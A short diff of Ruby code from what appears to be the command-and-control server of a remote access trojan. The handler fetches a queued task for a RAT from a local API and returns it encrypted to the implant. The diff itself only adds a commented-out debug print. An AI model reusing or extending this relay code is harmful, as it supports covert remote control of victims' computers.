@@ -38,6 +38,7 @@ class RestServlet < HTTPServlet::AbstractServlet
     uri = URI("http://localhost:1337/api/rats/#{rat}/get_task")
     task = Net::HTTP.get_response(uri)
     #send RAT the encrypted instruction
+    #puts task.body
     res.body = @crypto.enc(task.body)
   end
 
